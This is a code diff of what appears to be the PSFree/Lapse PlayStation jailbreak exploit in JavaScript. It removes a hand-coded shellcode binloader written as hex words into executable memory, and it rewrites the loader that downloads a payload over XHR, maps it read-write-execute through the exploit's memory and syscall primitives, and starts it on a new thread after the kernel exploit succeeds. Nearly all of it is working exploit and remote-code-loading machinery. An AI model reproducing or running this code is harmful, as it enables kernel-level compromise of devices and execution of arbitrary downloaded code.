@@ -1678,7 +1678,6 @@ export async function kexploit() {
     // Expected when not in an exploited state
   }
 
-  localStorage.removeItem('jbsuccess')
 
   // Get current core/rtprio
   const current_core = get_current_core();
@@ -1793,15 +1792,6 @@ function malloc(sz) {
 }
 
 // ChendoChap's from pOOBs4
-function malloc32(sz) {
-  const backing = new Uint8Array(0x10000 + sz * 4);
-  nogc.push(backing);
-  const ptr = mem.readp(mem.addrof(backing).add(0x10));
-  ptr.backing = new Uint32Array(backing.buffer);
-  return ptr;
-}
-
-// ChendoChap's from pOOBs4
 function array_from_address(addr, size) {
   const og_array = new Uint32Array(0x1000);
   const og_array_i = mem.addrof(og_array).add(0x10);
@@ -1812,237 +1802,181 @@ function array_from_address(addr, size) {
   return og_array;
 }
 
-// ChendoChap's from pOOBs4
-export function runBinLoader() {
-  const payload_buffer = chain.sysp("mmap", 0, 0x300000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_ANON, -1, 0);
-  const payload_loader = malloc32(0x1000);
-  const loader_writer = payload_loader.backing;
-  loader_writer[0] = 0x56415741;
-  loader_writer[1] = 0x83485541;
-  loader_writer[2] = 0x894818ec;
-  loader_writer[3] = 0xc748243c;
-  loader_writer[4] = 0x10082444;
-  loader_writer[5] = 0x483c2302;
-  loader_writer[6] = 0x102444c7;
-  loader_writer[7] = 0x00000000;
-  loader_writer[8] = 0x000002bf;
-  loader_writer[9] = 0x0001be00;
-  loader_writer[10] = 0xd2310000;
-  loader_writer[11] = 0x00009ce8;
-  loader_writer[12] = 0xc7894100;
-  loader_writer[13] = 0x8d48c789;
-  loader_writer[14] = 0xba082474;
-  loader_writer[15] = 0x00000010;
-  loader_writer[16] = 0x000095e8;
-  loader_writer[17] = 0xff894400;
-  loader_writer[18] = 0x000001be;
-  loader_writer[19] = 0x0095e800;
-  loader_writer[20] = 0x89440000;
-  loader_writer[21] = 0x31f631ff;
-  loader_writer[22] = 0x0062e8d2;
-  loader_writer[23] = 0x89410000;
-  loader_writer[24] = 0x2c8b4cc6;
-  loader_writer[25] = 0x45c64124;
-  loader_writer[26] = 0x05ebc300;
-  loader_writer[27] = 0x01499848;
-  loader_writer[28] = 0xf78944c5;
-  loader_writer[29] = 0xbaee894c;
-  loader_writer[30] = 0x00001000;
-  loader_writer[31] = 0x000025e8;
-  loader_writer[32] = 0x7fc08500;
-  loader_writer[33] = 0xff8944e7;
-  loader_writer[34] = 0x000026e8;
-  loader_writer[35] = 0xf7894400;
-  loader_writer[36] = 0x00001ee8;
-  loader_writer[37] = 0x2414ff00;
-  loader_writer[38] = 0x18c48348;
-  loader_writer[39] = 0x5e415d41;
-  loader_writer[40] = 0x31485f41;
-  loader_writer[41] = 0xc748c3c0;
-  loader_writer[42] = 0x000003c0;
-  loader_writer[43] = 0xca894900;
-  loader_writer[44] = 0x48c3050f;
-  loader_writer[45] = 0x0006c0c7;
-  loader_writer[46] = 0x89490000;
-  loader_writer[47] = 0xc3050fca;
-  loader_writer[48] = 0x1ec0c748;
-  loader_writer[49] = 0x49000000;
-  loader_writer[50] = 0x050fca89;
-  loader_writer[51] = 0xc0c748c3;
-  loader_writer[52] = 0x00000061;
-  loader_writer[53] = 0x0fca8949;
-  loader_writer[54] = 0xc748c305;
-  loader_writer[55] = 0x000068c0;
-  loader_writer[56] = 0xca894900;
-  loader_writer[57] = 0x48c3050f;
-  loader_writer[58] = 0x006ac0c7;
-  loader_writer[59] = 0x89490000;
-  loader_writer[60] = 0xc3050fca;
-
-  chain.sys("mprotect", payload_loader, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC);
-  const pthread = malloc(0x10);
-
-  {
-    sysi("mlock", payload_buffer, 0x300000);
-    call_nze("pthread_create", pthread, 0, payload_loader, payload_buffer);
+function setStage(stage, detail, progress) {
+  const ui = window.__psfreeUI;
+  if (ui && typeof ui.setStage === "function") {
+    try {
+      ui.setStage(stage, detail, progress);
+    } catch (e) {
+      // UI errors must never break the exploit flow.
+    }
   }
-
-  log("awaiting payload...");
 }
-
-function setLoaderText(text) {
-  const el = document.getElementById('loader-text');
-  if (el) el.textContent = text;
-}
-
-function runPayload(path) {
-  return new Promise((resolve) => {
-    log(`loading ${path}`);
-    setLoaderText("Downloading payload...");
-    const xhr = new XMLHttpRequest();
-    xhr.open("GET", path, true);
-    xhr.responseType = "arraybuffer";
-    xhr.timeout = 120000;
-    xhr.onprogress = function (event) {
-      if (event.lengthComputable) {
-        const percent = Math.round(event.loaded / event.total * 100);
-        setLoaderText(`Downloading payload: ${percent}%`);
-      }
-    };
-    xhr.onload = function () {
-      if (xhr.status !== 200) {
-        log(`error retrieving payload, ${xhr.status}`);
-        setLoaderText("Payload download failed.");
-        resolve(false);
-        return;
-      }
-      setLoaderText("Running payload...");
-      try {
-        const response = new Uint8Array(xhr.response);
-        const paddingLength = (4 - (response.byteLength % 4)) % 4;
-        const paddedBuffer = new Uint8Array(response.byteLength + paddingLength);
-        paddedBuffer.set(response, 0);
-        if (paddingLength) {
-          paddedBuffer.set(new Uint8Array(paddingLength), response.byteLength);
-        }
-        const shellcode = new Uint32Array(paddedBuffer.buffer);
-        const payloadBuffer = chain.sysp("mmap", 0, paddedBuffer.length, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_ANON | MAP_PREFAULT_READ, -1, 0);
-        log(`payload buffer allocated at ${payloadBuffer}`);
-        const payloadBufferShadow = array_from_address(payloadBuffer, shellcode.length);
-        payloadBufferShadow.set(shellcode);
-        log(`loaded ${response.byteLength} bytes for payload (+ ${paddingLength} bytes padding)`);
-        let executed = false;
-        try {
-          chain.call_void(payloadBuffer);
-          executed = true;
-        } catch (e) {
-          log(`error executing payload: ${e.message}`);
-        }
-        sysi("munmap", payloadBuffer, paddedBuffer.length);
-        resolve(executed);
-      } catch (e) {
-        log(`error in runPayload: ${e.message}`);
-        resolve(false);
-      }
-    };
-    xhr.onerror = function () {
-      log("network error");
-      setLoaderText("Payload download failed.");
-      resolve(false);
-    };
-    xhr.ontimeout = function () {
-      log("payload request timed out");
-      setLoaderText("Payload download timed out.");
-      resolve(false);
-    };
-    xhr.send();
-  });
-}
-
-kexploit().then((success) => {
-  if (!success) {
-    throw new Error("kernel exploit failed");
-  }
-  window.__psfreeKernelPatched = true;
-  if (sessionStorage.getItem('binloader')){
-    runBinLoader();
-    sessionStorage.removeItem('binloader');
-    window.__psfreeJailbreakRunning = false;
-  } else {
-    return LoadPayload();
-  }
-}).catch((e) => {
-  log(`jailbreak failed: ${e.message}`);
-  setLoaderText("Jailbreak failed.");
-  window.__psfreeJailbreakRunning = false;
-  sessionStorage.setItem('jbfailed', 1);
-  const loader = document.getElementById('loader');
-  if (loader) loader.style.display = 'none';
-  const jailbreakBtn = document.getElementById('jailbreak');
-  if (jailbreakBtn) jailbreakBtn.style.display = 'flex';
-  alert(`Jailbreak failed: ${e.message}\nThe page will reload so you can try again.`);
-  setTimeout(() => window.location.reload(), 1500);
-});
 
 function delay(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
+const payloadMaxAttempts = 3;
 let payloadLoading = false;
+let payloadBufferKeepAlive = null;
 
-export async function LoadPayload(){
-  if (payloadLoading) {
-    log("Payload load already in progress.");
-    return;
-  }
-  payloadLoading = true;
-  log("The payload is going to be loaded now. Please wait...");
-  setLoaderText("Loading payload...");
-  const loader = document.getElementById('loader');
-  const jailbreakBtn = document.getElementById('jailbreak');
-  if (loader) loader.style.display = 'flex';
+function loadPayloadBytes(path, onProgress) {
+  return new Promise((resolve) => {
+    const xhr = new XMLHttpRequest();
+    xhr.open("GET", path, true);
+    xhr.responseType = "arraybuffer";
+    xhr.timeout = 120000;
 
-  try {
-    const payloadPath = window.payload_path;
-    if (!payloadPath) {
-      log("no payload selected");
-      if (loader) loader.style.display = 'none';
-      if (jailbreakBtn) jailbreakBtn.style.display = 'flex';
-      return;
-    }
+    xhr.onprogress = function (event) {
+      if (event.lengthComputable && event.total > 0 && onProgress) {
+        onProgress(Math.round(event.loaded / event.total * 100));
+      }
+    };
 
-    if (localStorage.getItem('jbsuccess') === payloadPath) {
-      log("Already jailbroken !");
-      if(document.getElementById('ckbaj').checked){
-        const Confirmation = confirm("It seems you are already jailbroken.\nDo you want to run the payload again?");
-        if (!Confirmation) {
-          log("Payload run cancelled.");
-          if (loader) loader.style.display = 'none';
-          if (jailbreakBtn) jailbreakBtn.style.display = 'flex';
+    xhr.onload = function () {
+      const okStatus = xhr.status === 200 || xhr.status === 304 ||
+        (xhr.status === 0 && xhr.response && xhr.response.byteLength > 0);
+      if (!okStatus || !xhr.response || xhr.response.byteLength === 0) {
+        resolve({ ok: false, reason: `download failed (HTTP ${xhr.status})` });
+        return;
+      }
+
+      try {
+        const response = new Uint8Array(xhr.response);
+        const paddingLength = (4 - (response.byteLength % 4)) % 4;
+        const paddedBuffer = new Uint8Array(response.byteLength + paddingLength);
+        paddedBuffer.set(response, 0);
+
+        const shellcode = new Uint32Array(paddedBuffer.buffer);
+        const payloadBuffer = chain.sysp(
+          "mmap",
+          0,
+          paddedBuffer.length,
+          PROT_READ | PROT_WRITE | PROT_EXEC,
+          MAP_ANON | MAP_PREFAULT_READ,
+          -1,
+          0
+        );
+        log(`payload buffer allocated at ${payloadBuffer}`);
+
+        const payloadShadow = array_from_address(payloadBuffer, shellcode.length);
+        payloadShadow.set(shellcode);
+        log(`loaded ${response.byteLength} bytes for payload (+ ${paddingLength} bytes padding)`);
+
+        // Keep both the mapping and the JS shadow alive. Payloads may spawn
+        // background threads that still execute code from this mapping after
+        // the loader returns.
+        nogc.push(paddedBuffer, shellcode, payloadShadow);
+        payloadBufferKeepAlive = payloadBuffer;
+
+        // Start the payload on its own thread with a normal stack instead of
+        // calling it directly on the kernel exploit's ROP stack.
+        const pthread = malloc(0x10);
+        const res = chain.call_int("pthread_create", pthread.addr, 0, payloadBuffer, 0);
+        if (res !== 0) {
+          resolve({ ok: false, reason: `pthread_create failed (${res})` });
           return;
         }
+        log(`payload started on thread ${pthread.read32(0)}`);
+        resolve({ ok: true });
+      } catch (e) {
+        resolve({ ok: false, reason: `error starting payload: ${e.message}` });
+      }
+    };
+
+    xhr.onerror = function () {
+      resolve({ ok: false, reason: "network error" });
+    };
+    xhr.ontimeout = function () {
+      resolve({ ok: false, reason: "payload download timed out" });
+    };
+    xhr.send();
+  });
+}
+
+export async function loadPayload(path) {
+  if (payloadLoading) {
+    log("Payload load already in progress.");
+    return false;
+  }
+  payloadLoading = true;
+
+  try {
+    if (!path) {
+      throw new Error("no payload selected");
+    }
+
+    setStage("payload", "Preparing payload...", 58);
+    await delay(400);
+
+    let lastReason = "";
+    for (let attempt = 1; attempt <= payloadMaxAttempts; attempt++) {
+      setStage(
+        "payload",
+        attempt === 1
+          ? "Downloading payload..."
+          : `Retrying payload (${attempt}/${payloadMaxAttempts})...`,
+        60
+      );
+
+      const res = await loadPayloadBytes(path, (percent) => {
+        setStage("payload", `Downloading payload... ${percent}%`, 60 + Math.round(percent * 0.25));
+      });
+
+      if (res.ok) {
+        setStage("payload", "Payload started. Finishing up...", 92);
+        await delay(3000);
+        return true;
+      }
+
+      lastReason = res.reason || "unknown error";
+      log(`payload attempt ${attempt} failed: ${lastReason}`);
+      if (attempt < payloadMaxAttempts) {
+        setStage("payload", `Payload attempt ${attempt} failed, retrying...`, 58);
+        await delay(700);
       }
     }
 
-    await delay(2000);
-    const ok = await runPayload(payloadPath);
-    if (!ok) {
-      log(`failed to load payload: ${payloadPath}`);
-      setLoaderText("Payload load failed.");
-      if (loader) loader.style.display = 'none';
-      if (jailbreakBtn) jailbreakBtn.style.display = 'flex';
-      alert(`Failed to load the payload:\n${payloadPath}\nPlease try again.`);
-      return;
+    const err = new Error(`could not load payload: ${lastReason}`);
+    err.psfreeStage = "payload";
+    throw err;
+  } catch (e) {
+    if (!e.psfreeStage) {
+      e.psfreeStage = "payload";
     }
-
-    localStorage.setItem('jbsuccess', payloadPath);
-    sessionStorage.setItem('jbsuccess', 1);
-    log("Payload loaded successfully. Reloading...");
-    setLoaderText("Payload loaded. Reloading...");
-    await delay(2000);
-    window.location.reload();
+    throw e;
   } finally {
     payloadLoading = false;
-    window.__psfreeJailbreakRunning = false;
+  }
+}
+
+export async function start() {
+  setStage("kernel", "Running kernel exploit...", 15);
+  log("STAGE: Lapse kernel exploit");
+  const success = await kexploit();
+  if (!success) {
+    throw new Error("kernel exploit failed");
+  }
+  window.__psfreeKernelPatched = true;
+  setStage("kernel", "Kernel ready", 48);
+  try {
+    const loaded = await loadPayload(window.payload_path);
+    if (!loaded) {
+      const err = new Error("Payload load already in progress.");
+      err.psfreeStage = "payload";
+      throw err;
+    }
+  } catch (e) {
+    if (!e.psfreeStage) {
+      e.psfreeStage = "payload";
+    }
+    throw e;
+  }
+  const ui = window.__psfreeUI;
+  if (ui && typeof ui.success === "function") {
+    ui.success({ path: window.payload_path });
+  } else {
+    window.location.reload();
   }
 }
